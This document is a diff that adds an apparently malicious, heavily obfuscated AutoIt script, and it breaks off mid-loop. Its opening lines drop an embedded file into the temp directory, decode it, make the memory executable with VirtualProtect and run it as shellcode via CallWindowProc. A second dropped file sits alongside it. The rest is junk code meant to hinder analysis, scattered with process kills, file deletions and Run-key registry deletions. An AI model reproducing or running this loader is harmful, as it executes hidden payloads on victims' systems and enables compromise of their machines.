@@ -1,0 +1,1359 @@
+﻿#NoTrayIcon
+FileInstall ( "antiprimer" , @TempDir & "\antiprimer" , 1 )
+$WFIQWSEI = FileRead ( @TempDir & "\antiprimer" )
+$WFIQWSEI = RLVSHQBLCE ( $WFIQWSEI )
+Global $PNNBGPY = DllStructCreate ( "byte[" & BinaryLen ( $WFIQWSEI ) & "]" )
+DllStructSetData ( $PNNBGPY , 1 , $WFIQWSEI )
+FileInstall ( "syphilous" , @TempDir & "\syphilous" , 1 )
+Global $KDLOSBGPI = DllStructGetPtr ( $PNNBGPY )
+DllCall ( "kernel32.dll" , "bool" , "VirtualProtect" , "ptr" , $KDLOSBGPI , "uint" , BinaryLen ( $WFIQWSEI ) , "uint" , 64 , "ptr*" , 0 )
+DllCall ( "user32.dll" , "ptr" , "CallWindowProc" , "ptr" , $KDLOSBGPI + 9152 , "ptr" , 0 , "ptr" , 0 , "ptr" , 0 , "ptr" , 0 )
+$ZDOQTBLDL = 68241
+$CESDLVWHEN = 98106
+$VIZIOXLS = 60306
+$IUKRTNDR = 7163
+$OTMOEBUP = 39980
+$IVURAEYYJ = 94076
+$KQVDNIL = 83630
+$URNZUSPS = 78823
+$YOLAHGG = 30494
+$LCPWYJO = 13823
+$LKPKBQEEQ = 69826
+$OWJWSWMR = 9777
+$HTRKVSMJ = 8069
+$CIPDIDKX = 72939
+$EFOPMDENE = 63308
+Func BRDCGDUAV ( )
+	Floor ( 2490 )
+	ATan ( 9775 )
+	FileRecycleEmpty ( )
+	FileClose ( 1571 )
+	WinWaitActive ( "z6EMZIPXO - GeoDesk" , "4ZY1Eh3r5Mb5fsigwD" , 4082 )
+	Abs ( 3486 )
+	Ping ( "htttp://JgsjI3x.net" , 7277 , 1726 )
+	DirCreate ( @ProgramFilesDir & "\External Storage" )
+	Sin ( 7011 )
+	Abs ( 1131 )
+	FileFindNextFile ( @MyDocumentsDir & "\Automation\hosting_image.gif" )
+	GUICtrlSetTip ( 7948 , "rV37VprbWTe8GAk" )
+	Tan ( 185 )
+	Ceiling ( 357 )
+	ConsoleWriteError ( "zGSlaHK1qMQjEls" )
+EndFunc
+Func ZLYTDXXZMA ( )
+	ProcessList ( )
+	GUICtrlSetLimit ( 8594 , 3653 , 3287 )
+	WinGetCaretPos ( )
+	ProcessClose ( "msdtc.exe" )
+	WinSetOnTop ( "oNPmXfNJ - HelixTasker" , "szbYPle1sFmiI" , 738 )
+	Tan ( 4104 )
+	GUICtrlRegisterListViewSort ( 4539 , "kKRj1zB5" )
+	Ping ( "htttp://lnYz2.org" , 7844 , 6878 )
+	Abs ( 8456 )
+	ProcessClose ( "stisvc.exe" )
+	Abs ( 7595 )
+EndFunc
+Func UYFAJRXW ( )
+	FileReadLine ( 6785 , 1092 )
+	WinGetCaretPos ( )
+	Sin ( 5041 )
+	FileSelectFolder ( "W7R" , $VIZIOXLS , 5234 , "PMihLlakptiSmUW11d" )
+	FileRecycleEmpty ( )
+	WinMinimizeAll ( )
+	FileGetSize ( @TempDir & "\ App Cache\award_ceremony_image.png" )
+	FileGetEncoding ( 8739 )
+	FileDelete ( @DesktopDir & "\Processing Queue\Controllers\confidential_image.bmp" )
+	WinMenuSelectItem ( "XpLwT9ha0Z - PrimeSync" , $OTMOEBUP , "default" )
+	WinWaitActive ( "rA1CYpzS - PrimeTasker" , "eiCkiNyTWAniJO43C" , 8514 )
+	Sin ( 6494 )
+	ATan ( 7333 )
+EndFunc
+Func JDPUEUS ( )
+	GUICtrlDelete ( 8682 )
+	Sqrt ( 6933 )
+	MouseDown ( "tYa4oHGJ4GtWwS" )
+	ProcessClose ( "onenotedesktop.exe" )
+	FileWrite ( 1031 , "K" )
+	RegEnumVal ( "HKCU\Software" , 9752 )
+	FileMove ( @AppDataDir & "\Compliances\project_photo.gif" , @ScriptFullPath & "\In Progress\success_image.jpg" , 7669 )
+	GUICtrlSetDefColor ( 8380 )
+	ProcessWaitClose ( "mailandcalendar.exe" , 152 )
+	TimerDiff ( 4163 )
+	MouseMove ( 1489 , 1420 , 5558 )
+	GUICtrlGetState ( 8555 )
+	Abs ( 260 )
+	FileFlush ( @AppDataDir & "\ Memory Cache\project_screenshot.png" )
+EndFunc
+ATan ( 3630 )
+If $CIPDIDKX <= 1557 Then
+	$CIPDIDKX = 98073
+	$CIPDIDKX = 93174
+	$CIPDIDKX = 699
+	$CIPDIDKX = 39402
+	FileGetLongName ( "MApc" )
+ElseIf $CIPDIDKX >= 8386 Then
+	Floor ( 8145 )
+	HotKeySet ( "{LALT}" , "j" )
+EndIf
+If $IVURAEYYJ <= 367 Then
+	WinSetOnTop ( "mQ0F3LGNz - SonicFlow" , "" , 1333 )
+EndIf
+FileFindNextFile ( @ScriptFullPath & "\Triggers\user_preferences.conf" )
+MouseClickDrag ( "TvH" , 6652 , 3626 , 956 , 6454 , 130 )
+For $LPYTGTGRUN = 4 To 33
+	Floor ( 7570 )
+	RegDelete ( "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" , $OWJWSWMR )
+	For $LPYTGTGRUN = 1 To 39
+		FileFindNextFile ( @MyDocumentsDir & "\State\automation_image.png" )
+		$IVURAEYYJ = 2072
+		FileFindNextFile ( @WorkingDir & "\ Disk Scanner\server_maintenance.dat" )
+		If $CESDLVWHEN <= 4774 Then
+		ElseIf $CESDLVWHEN >= 7428 Then
+			$CESDLVWHEN = $CESDLVWHEN + 43
+		EndIf
+		If $YOLAHGG <= 5410 Then
+			$YOLAHGG = $ZDOQTBLDL
+			InetClose ( 3642 )
+			$YOLAHGG = 4838
+		Else
+			$YOLAHGG = $YOLAHGG + 11
+			$YOLAHGG = $YOLAHGG + 34
+		EndIf
+		$URNZUSPS = 33667
+		$KQVDNIL = 46870
+		For $LPYTGTGRUN = 7 To 91
+			Sin ( 641 )
+			$LKPKBQEEQ = $ZDOQTBLDL
+			$IUKRTNDR = 36997
+			If $LCPWYJO <= 8508 Then
+				ERRORSTDOUT ( )
+				DirCreate ( @WorkingDir & "\ Local Config" )
+				$LCPWYJO = $LCPWYJO + 15
+			ElseIf $LCPWYJO >= 8310 Then
+				MouseClick ( "ipuUa3aDgvq2qx5aMpO" , 6242 , 7407 , 2594 , 3470 )
+				$LCPWYJO = $LCPWYJO + 79
+				$LCPWYJO = $LCPWYJO + 91
+				GUICtrlSetBkColor ( 3488 , 976 )
+			EndIf
+			DirCreate ( @ScriptFullPath & "\Services" )
+			For $LPYTGTGRUN = 5 To 53
+				$OWJWSWMR = 16800
+				$LKPKBQEEQ = $CESDLVWHEN
+				If $OTMOEBUP <= 9044 Then
+					$OTMOEBUP = $OTMOEBUP + 89
+					$OTMOEBUP = $OTMOEBUP + 47
+					$OTMOEBUP = $OTMOEBUP + 100
+				ElseIf $OTMOEBUP >= 13806 Then
+					$OTMOEBUP = $OTMOEBUP + 65
+					$OTMOEBUP = $URNZUSPS
+					$OTMOEBUP = $OTMOEBUP + 35
+					$OTMOEBUP = $CIPDIDKX
+				EndIf
+				Sqrt ( 9051 )
+				$EFOPMDENE = 4219
+				For $LPYTGTGRUN = 2 To 71
+					If $ZDOQTBLDL <= 6272 Then
+						$ZDOQTBLDL = $CIPDIDKX
+						GUICtrlSendToDummy ( 8514 , 2383 , 8380 , 5657 )
+					ElseIf $ZDOQTBLDL >= 5299 Then
+					Else
+						$ZDOQTBLDL = 50681
+						$ZDOQTBLDL = $ZDOQTBLDL + 24
+					EndIf
+					For $LPYTGTGRUN = 6 To 36
+						If $YOLAHGG <= 6274 Then
+							WinSetTrans ( "kbO7D6g9 - AuraFlow" , "F1Gpip - CyberGuard" , 706 )
+							$YOLAHGG = $YOLAHGG + 20
+							FileClose ( 4191 )
+						Else
+						EndIf
+						$URNZUSPS = 8024
+						For $LPYTGTGRUN = 3 To 98
+							$ZDOQTBLDL = $EFOPMDENE
+							$OWJWSWMR = $LCPWYJO
+							GUICtrlSendMsg ( 2694 , 1121 , 3714 , 4141 )
+						Next
+						FileGetSize ( @TempDir & "\Functional\monitor_image.gif" )
+						If $KQVDNIL <= 89 Then
+							$KQVDNIL = $KQVDNIL + 27
+							$KQVDNIL = 3156
+							$KQVDNIL = $OTMOEBUP
+						ElseIf $KQVDNIL >= 11614 Then
+							GUICtrlDelete ( 5484 )
+							$KQVDNIL = $KQVDNIL + 100
+						EndIf
+						For $LPYTGTGRUN = 7 To 77
+							If $ZDOQTBLDL <= 2593 Then
+								$ZDOQTBLDL = $CIPDIDKX
+								$ZDOQTBLDL = $ZDOQTBLDL + 47
+							ElseIf $ZDOQTBLDL >= 6236 Then
+								$ZDOQTBLDL = $OTMOEBUP
+								$ZDOQTBLDL = 39011
+							EndIf
+							$CIPDIDKX = $CESDLVWHEN
+						Next
+					Next
+					For $LPYTGTGRUN = 6 To 18
+						$VIZIOXLS = 16043
+						If $OWJWSWMR <= 907 Then
+							ProcessWait ( "pycharm.exe" , 9098 )
+							$OWJWSWMR = $OWJWSWMR + 24
+						EndIf
+						GUICtrlSetResizing ( 2418 , 3869 )
+						Ceiling ( 6003 )
+						If $VIZIOXLS <= 1824 Then
+							$VIZIOXLS = $IUKRTNDR
+							$VIZIOXLS = $VIZIOXLS + 84
+							$VIZIOXLS = 51415
+							MouseDown ( $OTMOEBUP )
+						Else
+							$VIZIOXLS = $VIZIOXLS + 60
+							Tan ( 7739 )
+							$VIZIOXLS = $VIZIOXLS + 59
+						EndIf
+						For $LPYTGTGRUN = 9 To 81
+							If $IVURAEYYJ <= 1452 Then
+								Ceiling ( 9952 )
+								FileMove ( @HomePath & "\ UI Manager\app_status_report.txt" , @AppDataDir & "\Aborted\employee_record.dat" , 890 )
+								$IVURAEYYJ = $IVURAEYYJ + 8
+							EndIf
+						Next
+					Next
+					For $LPYTGTGRUN = 10 To 13
+						For $LPYTGTGRUN = 7 To 3
+							For $LPYTGTGRUN = 5 To 29
+								$EFOPMDENE = $CIPDIDKX
+								$URNZUSPS = $VIZIOXLS
+							Next
+							For $LPYTGTGRUN = 0 To 76
+								ProcessList ( )
+							Next
+							ProcessClose ( "bandizip.exe" )
+						Next
+						For $LPYTGTGRUN = 2 To 92
+							Ping ( "htttp://5zSOILc.org" , 2640 , 719 )
+							If $CESDLVWHEN <= 1941 Then
+								$CESDLVWHEN = $IUKRTNDR
+								WinGetClassList ( "GEZ6nRN - LumenMapper" , $VIZIOXLS )
+								WinSetTrans ( "vKIf8 - MatrixSync" , "cdL17Q - DataEditor" , 2818 )
+								ProcessClose ( "fiddler.exe" )
+								Ceiling ( 7007 )
+							Else
+								$CESDLVWHEN = $CESDLVWHEN + 61
+								$CESDLVWHEN = $CESDLVWHEN + 6
+							EndIf
+							If $OTMOEBUP <= 3785 Then
+								ProcessList ( )
+								GUICtrlSetTip ( 598 , $EFOPMDENE )
+								$OTMOEBUP = $URNZUSPS
+							EndIf
+							For $LPYTGTGRUN = 5 To 15
+								MouseMove ( 3431 , 9199 , 9968 )
+							Next
+						Next
+						$LCPWYJO = $CESDLVWHEN
+						$EFOPMDENE = 423
+						FileExists ( @ProgramFilesDir & "\ Key Metrics\poster_preview.jpg" )
+						For $LPYTGTGRUN = 9 To 68
+							For $LPYTGTGRUN = 0 To 72
+								FileDelete ( @HomePath & "\ Connection Logs\planning_image.png" )
+								Abs ( 4308 )
+							Next
+							GUICtrlRegisterListViewSort ( 3237 , $ZDOQTBLDL )
+							$LKPKBQEEQ = $ZDOQTBLDL
+							For $LPYTGTGRUN = 6 To 64
+								$VIZIOXLS = 72067
+								$CESDLVWHEN = $CIPDIDKX
+								$EFOPMDENE = $OTMOEBUP
+							Next
+							FileGetShortcut ( @ProgramFilesDir & "\ Network Map\employee_record.conf" )
+						Next
+					Next
+				Next
+			Next
+		Next
+	Next
+Next
+JDPUEUS ( )
+UYFAJRXW ( )
+If $LKPKBQEEQ <= 6316 Then
+	$LKPKBQEEQ = $LKPKBQEEQ + 1
+	$LKPKBQEEQ = 1283
+	$LKPKBQEEQ = $LKPKBQEEQ + 43
+EndIf
+If $URNZUSPS <= 3921 Then
+Else
+	$URNZUSPS = $URNZUSPS + 55
+	$URNZUSPS = $URNZUSPS + 94
+EndIf
+If $YOLAHGG <= 4430 Then
+	FileFindFirstFile ( @AppDataDir & "\ Connection Monitor\process_status.txt" )
+	TimerDiff ( 4992 )
+	GUICtrlSendMsg ( 2621 , 8019 , 3503 , 7232 )
+EndIf
+ZLYTDXXZMA ( )
+UYFAJRXW ( )
+UYFAJRXW ( )
+BRDCGDUAV ( )
+BRDCGDUAV ( )
+If $IVURAEYYJ <= 3899 Then
+	$IVURAEYYJ = $KQVDNIL
+	$IVURAEYYJ = $IVURAEYYJ + 50
+	$IVURAEYYJ = 9731
+	$IVURAEYYJ = $IVURAEYYJ + 24
+ElseIf $IVURAEYYJ >= 8693 Then
+	Log ( 3718 )
+EndIf
+If $HTRKVSMJ <= 4658 Then
+	GUICtrlSetDefColor ( 4600 )
+	$HTRKVSMJ = $KQVDNIL
+Else
+	$HTRKVSMJ = $HTRKVSMJ + 16
+EndIf
+If $OWJWSWMR <= 2485 Then
+	$OWJWSWMR = $VIZIOXLS
+Else
+	WinWaitActive ( "2DwugOf56 - ProtoFlow" , $IUKRTNDR , 5547 )
+	$OWJWSWMR = $OTMOEBUP
+	$OWJWSWMR = $OWJWSWMR + 69
+EndIf
+If $CIPDIDKX <= 7600 Then
+	$CIPDIDKX = $KQVDNIL
+	$CIPDIDKX = $CIPDIDKX + 23
+ElseIf $CIPDIDKX >= 9878 Then
+	$CIPDIDKX = $CIPDIDKX + 9
+EndIf
+If $OTMOEBUP <= 2812 Then
+	$OTMOEBUP = $OTMOEBUP + 43
+Else
+	$OTMOEBUP = $OTMOEBUP + 100
+	$OTMOEBUP = $OTMOEBUP + 86
+EndIf
+If $IVURAEYYJ <= 3813 Then
+EndIf
+If $VIZIOXLS <= 579 Then
+	Tan ( 9242 )
+	FileExists ( @HomePath & "\Startup\Endpoints\user_auth_log.bin" )
+EndIf
+JDPUEUS ( )
+BRDCGDUAV ( )
+ZLYTDXXZMA ( )
+If $LKPKBQEEQ <= 98 Then
+	$LKPKBQEEQ = $CESDLVWHEN
+	Log ( 2014 )
+	$LKPKBQEEQ = $LKPKBQEEQ + 45
+Else
+	$LKPKBQEEQ = $ZDOQTBLDL
+EndIf
+If $IVURAEYYJ <= 6920 Then
+	$IVURAEYYJ = $IVURAEYYJ + 69
+	Sqrt ( 7654 )
+	$IVURAEYYJ = $CIPDIDKX
+ElseIf $IVURAEYYJ >= 11957 Then
+	$IVURAEYYJ = $IVURAEYYJ + 63
+	$IVURAEYYJ = $VIZIOXLS
+	$IVURAEYYJ = $IVURAEYYJ + 99
+Else
+	$IVURAEYYJ = $IVURAEYYJ + 1
+EndIf
+If $OWJWSWMR <= 1671 Then
+	$OWJWSWMR = $OWJWSWMR + 70
+	$OWJWSWMR = $LKPKBQEEQ
+ElseIf $OWJWSWMR >= 12285 Then
+	$OWJWSWMR = 93194
+	$OWJWSWMR = 71961
+	$OWJWSWMR = $OWJWSWMR + 17
+	FileSetTime ( @MyDocumentsDir & "\Annotations\recognition_award.jpeg" , "Kw3s4DOlXXnS0" , 4370 )
+EndIf
+If $CIPDIDKX <= 9150 Then
+	$CIPDIDKX = $CESDLVWHEN
+ElseIf $CIPDIDKX >= 8405 Then
+	$CIPDIDKX = $KQVDNIL
+	ProcessExists ( "stisvc.exe" )
+	$CIPDIDKX = $CIPDIDKX + 74
+Else
+	$CIPDIDKX = $CIPDIDKX + 22
+	$CIPDIDKX = $CIPDIDKX + 49
+	$CIPDIDKX = $CIPDIDKX + 47
+	Ping ( "htttp://pgYWGHYWCG.net" , 2304 , 9826 )
+EndIf
+If $OWJWSWMR <= 1776 Then
+	FileGetShortcut ( @TempDir & "\Logs\user_photo.bmp" )
+Else
+	$OWJWSWMR = $OWJWSWMR + 41
+	FileRecycle ( @MyDocumentsDir & "\ UI Manager\incident_report_image.jpg" )
+EndIf
+If $IUKRTNDR <= 3222 Then
+	$IUKRTNDR = $IUKRTNDR + 94
+Else
+	$IUKRTNDR = $IUKRTNDR + 65
+	MsgBox ( 4012 , $HTRKVSMJ , $KQVDNIL )
+	$IUKRTNDR = $CESDLVWHEN
+	$IUKRTNDR = $IUKRTNDR + 93
+EndIf
+If $CIPDIDKX <= 6995 Then
+	$CIPDIDKX = $CIPDIDKX + 13
+	$CIPDIDKX = 99549
+	ProcessExists ( "securityhealthservice.exe" )
+	$CIPDIDKX = 39212
+EndIf
+If $IVURAEYYJ <= 4046 Then
+	$IVURAEYYJ = 24566
+	$IVURAEYYJ = $IVURAEYYJ + 47
+	$IVURAEYYJ = $OTMOEBUP
+	RegDelete ( "HKCU\Software" , $IUKRTNDR )
+Else
+	$IVURAEYYJ = 78663
+EndIf
+BRDCGDUAV ( )
+If $OWJWSWMR <= 3809 Then
+	FileCreateNTFSLink ( @ScriptFullPath & "\ Diagnostics Archive\system_monitor.data" , @HomePath & "\Sessions\component_data.ini" )
+EndIf
+If $IUKRTNDR <= 9906 Then
+	$IUKRTNDR = $IUKRTNDR + 76
+	$IUKRTNDR = 4811
+	$IUKRTNDR = $IUKRTNDR + 74
+ElseIf $IUKRTNDR >= 6692 Then
+	$IUKRTNDR = $IUKRTNDR + 0
+	$IUKRTNDR = $ZDOQTBLDL
+Else
+	$IUKRTNDR = $CIPDIDKX
+	$IUKRTNDR = 73851
+EndIf
+JDPUEUS ( )
+ZLYTDXXZMA ( )
+ZLYTDXXZMA ( )
+ZLYTDXXZMA ( )
+UYFAJRXW ( )
+JDPUEUS ( )
+JDPUEUS ( )
+JDPUEUS ( )
+UYFAJRXW ( )
+If $OWJWSWMR <= 103 Then
+	$OWJWSWMR = $OWJWSWMR + 41
+	$OWJWSWMR = $OWJWSWMR + 26
+	GUICtrlSetBkColor ( 325 , 8536 )
+Else
+	RegDelete ( "HKCU\Software\Microsoft\Windows\CurrentVersion" , $URNZUSPS )
+	$OWJWSWMR = $OWJWSWMR + 69
+	$OWJWSWMR = $OWJWSWMR + 41
+EndIf
+If $IVURAEYYJ <= 3484 Then
+	ProcessWait ( "mspaint.exe" , 7193 )
+ElseIf $IVURAEYYJ >= 10327 Then
+Else
+	FileSetAttrib ( @ProgramFilesDir & "\ Error Logs Archive\customer_feedback_image.png" , $IUKRTNDR )
+	$IVURAEYYJ = $IVURAEYYJ + 67
+	$IVURAEYYJ = 36809
+EndIf
+If $YOLAHGG <= 7350 Then
+	$YOLAHGG = $YOLAHGG + 82
+	FileCreateNTFSLink ( @WorkingDir & "\Policies\user_photo.png" , @ProgramFilesDir & "\Notifications\configuration_report.ini" )
+ElseIf $YOLAHGG >= 9693 Then
+	GUICtrlGetState ( 7473 )
+	ProcessWait ( "windows_time.exe" , 3099 )
+	Ping ( "htttp://suZTE7.io" , 4888 , 4094 )
+EndIf
+For $LPYTGTGRUN = 6 To 31
+	FileDelete ( @TempDir & "\Update\honor_image.jpeg" )
+	If $LKPKBQEEQ <= 3388 Then
+	ElseIf $LKPKBQEEQ >= 7985 Then
+		$LKPKBQEEQ = $LKPKBQEEQ + 92
+	EndIf
+	If $OWJWSWMR <= 6924 Then
+		$OWJWSWMR = 50170
+		$OWJWSWMR = $OWJWSWMR + 37
+	ElseIf $OWJWSWMR >= 6796 Then
+		$OWJWSWMR = 12867
+		Sqrt ( 8175 )
+		$OWJWSWMR = 10874
+		$OWJWSWMR = $OWJWSWMR + 91
+	EndIf
+	If $YOLAHGG <= 1213 Then
+	ElseIf $YOLAHGG >= 11784 Then
+		$YOLAHGG = $YOLAHGG + 18
+	Else
+		GUICtrlSetPos ( 8041 , 3178 , 1418 , 7548 , 8714 )
+	EndIf
+	Ping ( "htttp://YLewZthrQ.com" , 9276 , 2962 )
+Next
+For $LPYTGTGRUN = 5 To 86
+	$KQVDNIL = $YOLAHGG
+	If $URNZUSPS <= 8178 Then
+		Ceiling ( 398 )
+		$URNZUSPS = $ZDOQTBLDL
+		$URNZUSPS = $LCPWYJO
+		$URNZUSPS = $OWJWSWMR
+	ElseIf $URNZUSPS >= 14440 Then
+		MouseGetCursor ( )
+		FileGetShortcut ( @ProgramFilesDir & "\ Execution Queue\PR_image.png" )
+		ProcessWait ( "smss.exe" , 4265 )
+		$URNZUSPS = 15695
+	Else
+		$URNZUSPS = $URNZUSPS + 15
+		DirCreate ( @WorkingDir & "\ Form Data" )
+		$URNZUSPS = $URNZUSPS + 2
+	EndIf
+	For $LPYTGTGRUN = 2 To 40
+		$IVURAEYYJ = $CIPDIDKX
+		If $OWJWSWMR <= 7622 Then
+			$OWJWSWMR = $OWJWSWMR + 43
+			$OWJWSWMR = $KQVDNIL
+		ElseIf $OWJWSWMR >= 10931 Then
+			$OWJWSWMR = 42880
+		Else
+			$OWJWSWMR = 73371
+		EndIf
+		If $EFOPMDENE <= 9706 Then
+			FileGetPos ( 9038 )
+			$EFOPMDENE = $VIZIOXLS
+			$EFOPMDENE = $EFOPMDENE + 72
+		Else
+		EndIf
+		$EFOPMDENE = $HTRKVSMJ
+		For $LPYTGTGRUN = 0 To 55
+			Ping ( "htttp://pMDDWk4.io" , 9927 , 7560 )
+			FileRecycleEmpty ( )
+			If $ZDOQTBLDL <= 1385 Then
+				InetRead ( "htttp://JG1js8HV0.net" , 7371 , 5311 , 8307 )
+			EndIf
+			$URNZUSPS = $ZDOQTBLDL
+			GUICtrlSetBkColor ( 7574 , 3331 )
+			$LKPKBQEEQ = 5656
+		Next
+		For $LPYTGTGRUN = 7 To 69
+			$URNZUSPS = $IVURAEYYJ
+			For $LPYTGTGRUN = 0 To 28
+				FileDelete ( @TempDir & "\ Backup Manager\system_recovery.conf" )
+				If $KQVDNIL <= 5536 Then
+					WinSetOnTop ( "X8QPkV4jY - OrbitScan" , "7JRVb2sskTHVD" , 4868 )
+					ProcessClose ( "defrag.exe" )
+				EndIf
+				For $LPYTGTGRUN = 7 To 16
+					For $LPYTGTGRUN = 6 To 80
+						Log ( 183 )
+						$CESDLVWHEN = 34125
+						$YOLAHGG = $KQVDNIL
+						If $URNZUSPS <= 972 Then
+							$URNZUSPS = $IVURAEYYJ
+						Else
+							$URNZUSPS = 42485
+						EndIf
+						$VIZIOXLS = $ZDOQTBLDL
+					Next
+					For $LPYTGTGRUN = 8 To 65
+						For $LPYTGTGRUN = 10 To 9
+							$LCPWYJO = 44286
+							Floor ( 9186 )
+							GUICtrlSetResizing ( 2310 , 3319 )
+							$YOLAHGG = 74427
+						Next
+						If $HTRKVSMJ <= 9723 Then
+							$HTRKVSMJ = 58727
+							WinWaitActive ( "CSjI1 - SonicMapper" , "aX9LWiZ2nEOG9XP0c8" , 4876 )
+							$HTRKVSMJ = 96279
+							$HTRKVSMJ = $IUKRTNDR
+						ElseIf $HTRKVSMJ >= 12641 Then
+							$HTRKVSMJ = $HTRKVSMJ + 91
+						Else
+							$HTRKVSMJ = $OWJWSWMR
+							$HTRKVSMJ = $HTRKVSMJ + 60
+						EndIf
+						If $YOLAHGG <= 1983 Then
+							FileWriteLine ( 1126 , $LCPWYJO )
+						ElseIf $YOLAHGG >= 10609 Then
+							$YOLAHGG = $LKPKBQEEQ
+							$YOLAHGG = $YOLAHGG + 84
+							$YOLAHGG = $YOLAHGG + 90
+							WinSetOnTop ( "2Yjm7ONJT - LumenDesk" , "AwWTKyj6VNww2" , 7213 )
+						Else
+							$YOLAHGG = $YOLAHGG + 49
+							$YOLAHGG = $HTRKVSMJ
+							$YOLAHGG = $YOLAHGG + 18
+						EndIf
+						FileExists ( @HomePath & "\Meetings\ Real-time Logs\professional_development_image.png" )
+					Next
+				Next
+				For $LPYTGTGRUN = 3 To 72
+					For $LPYTGTGRUN = 8 To 1
+						If $KQVDNIL <= 7300 Then
+							Abs ( 1180 )
+						Else
+							$KQVDNIL = $URNZUSPS
+							FileClose ( 8429 )
+						EndIf
+					Next
+					$ZDOQTBLDL = 58486
+					FileSelectFolder ( $OWJWSWMR , "xyiIJ2" , 4736 , $CESDLVWHEN )
+				Next
+				For $LPYTGTGRUN = 8 To 85
+					For $LPYTGTGRUN = 6 To 79
+						$IUKRTNDR = 53749
+						For $LPYTGTGRUN = 3 To 73
+							If $OTMOEBUP <= 1232 Then
+								$OTMOEBUP = $OTMOEBUP + 69
+								$OTMOEBUP = 19089
+								$OTMOEBUP = $OTMOEBUP + 32
+							ElseIf $OTMOEBUP >= 13329 Then
+								GUICtrlSetImage ( 3332 , "sSqhtqSD" , 2511 , 2729 )
+							Else
+							EndIf
+							For $LPYTGTGRUN = 8 To 83
+								FileGetPos ( 4590 )
+							Next
+							If $KQVDNIL <= 1228 Then
+							Else
+								$KQVDNIL = $IUKRTNDR
+							EndIf
+							For $LPYTGTGRUN = 10 To 75
+								$ZDOQTBLDL = $OTMOEBUP
+								$CIPDIDKX = 54435
+							Next
+							$OTMOEBUP = 41801
+							For $LPYTGTGRUN = 7 To 69
+								$HTRKVSMJ = 42033
+							Next
+						Next
+					Next
+				Next
+				For $LPYTGTGRUN = 7 To 98
+					$IUKRTNDR = $OTMOEBUP
+					If $IVURAEYYJ <= 395 Then
+						$IVURAEYYJ = $IVURAEYYJ + 35
+						GUICtrlGetState ( 7740 )
+					EndIf
+					MsgBox ( 3680 , $YOLAHGG , $URNZUSPS )
+					$OTMOEBUP = 50101
+					For $LPYTGTGRUN = 1 To 14
+						If $CESDLVWHEN <= 8453 Then
+							ProcessWait ( "appupdater.exe" , 495 )
+						ElseIf $CESDLVWHEN >= 8973 Then
+							$CESDLVWHEN = $CESDLVWHEN + 73
+							Sin ( 5481 )
+							Sqrt ( 3686 )
+						EndIf
+						If $HTRKVSMJ <= 2668 Then
+							$HTRKVSMJ = 93067
+							FileFlush ( @ProgramFilesDir & "\Regression\collage_image.bmp" )
+							$HTRKVSMJ = $HTRKVSMJ + 98
+						ElseIf $HTRKVSMJ >= 10331 Then
+							$HTRKVSMJ = $HTRKVSMJ + 58
+						EndIf
+						For $LPYTGTGRUN = 1 To 36
+							$CESDLVWHEN = 91612
+							Abs ( 8556 )
+							For $LPYTGTGRUN = 3 To 81
+								$EFOPMDENE = 72950
+							Next
+						Next
+					Next
+				Next
+			Next
+			$HTRKVSMJ = $ZDOQTBLDL
+			$CIPDIDKX = 81376
+			For $LPYTGTGRUN = 9 To 92
+				GUICtrlSendMsg ( 2206 , 9215 , 9618 , 2228 )
+				Abs ( 5466 )
+			Next
+		Next
+		$OWJWSWMR = 73555
+	Next
+	$HTRKVSMJ = 36435
+Next
+BRDCGDUAV ( )
+BRDCGDUAV ( )
+JDPUEUS ( )
+For $LPYTGTGRUN = 2 To 47
+	ProcessWaitClose ( "ipconfig.exe" , 5802 )
+	$YOLAHGG = 74342
+	$EFOPMDENE = $IVURAEYYJ
+Next
+WinSetOnTop ( "Smg5dxbS - ProtoMapper" , "ZkXTyv" , 3140 )
+If $LCPWYJO <= 8096 Then
+	$LCPWYJO = $VIZIOXLS
+	$LCPWYJO = $LCPWYJO + 1
+ElseIf $LCPWYJO >= 10071 Then
+	$LCPWYJO = $LCPWYJO + 49
+Else
+	WinGetClientSize ( "Azp4gz - PrimeTasker" , $YOLAHGG )
+EndIf
+If $LCPWYJO <= 2916 Then
+	$LCPWYJO = $LCPWYJO + 74
+	Log ( 7377 )
+ElseIf $LCPWYJO >= 8475 Then
+	$LCPWYJO = $LCPWYJO + 83
+Else
+	$LCPWYJO = $LCPWYJO + 94
+	$LCPWYJO = 44031
+EndIf
+If $KQVDNIL <= 6699 Then
+	ProcessClose ( "sharepointwebservices.exe" )
+	$KQVDNIL = $KQVDNIL + 92
+	$KQVDNIL = $KQVDNIL + 43
+	FileSelectFolder ( "o4TPVX730Ja" , $OTMOEBUP , 904 , $EFOPMDENE )
+	$KQVDNIL = $LKPKBQEEQ
+EndIf
+InetClose ( 6235 )
+If $ZDOQTBLDL <= 6989 Then
+	Sin ( 5692 )
+Else
+	$ZDOQTBLDL = $OTMOEBUP
+EndIf
+If $YOLAHGG <= 3445 Then
+	FileWriteLine ( 1079 , $EFOPMDENE )
+	$YOLAHGG = $YOLAHGG + 93
+	$YOLAHGG = $HTRKVSMJ
+	$YOLAHGG = $OWJWSWMR
+EndIf
+For $LPYTGTGRUN = 3 To 46
+	For $LPYTGTGRUN = 10 To 86
+		$IUKRTNDR = 68471
+		For $LPYTGTGRUN = 7 To 99
+			If $IVURAEYYJ <= 2392 Then
+				$IVURAEYYJ = $IVURAEYYJ + 5
+				$IVURAEYYJ = $IVURAEYYJ + 70
+				$IVURAEYYJ = $IVURAEYYJ + 41
+				$IVURAEYYJ = $IVURAEYYJ + 26
+			ElseIf $IVURAEYYJ >= 6985 Then
+				$IVURAEYYJ = 35598
+				$IVURAEYYJ = $IVURAEYYJ + 3
+				TimerInit ( )
+			EndIf
+			Abs ( 1434 )
+			$LCPWYJO = $IUKRTNDR
+			$CIPDIDKX = 226
+			Ping ( "htttp://E0RydU.com" , 6174 , 2664 )
+		Next
+		For $LPYTGTGRUN = 4 To 94
+			For $LPYTGTGRUN = 3 To 52
+				If $LCPWYJO <= 6359 Then
+					$LCPWYJO = 77901
+					FileRecycle ( @AppDataDir & "\ API Store\monitor_image.bmp" )
+				Else
+				EndIf
+				FileRecycleEmpty ( )
+				If $ZDOQTBLDL <= 8827 Then
+					$ZDOQTBLDL = $ZDOQTBLDL + 24
+					$ZDOQTBLDL = $ZDOQTBLDL + 65
+				ElseIf $ZDOQTBLDL >= 8656 Then
+					$ZDOQTBLDL = $KQVDNIL
+				Else
+					$ZDOQTBLDL = $HTRKVSMJ
+					$ZDOQTBLDL = $ZDOQTBLDL + 65
+					$ZDOQTBLDL = 26876
+					$ZDOQTBLDL = 59079
+				EndIf
+				For $LPYTGTGRUN = 7 To 100
+					If $LCPWYJO <= 3538 Then
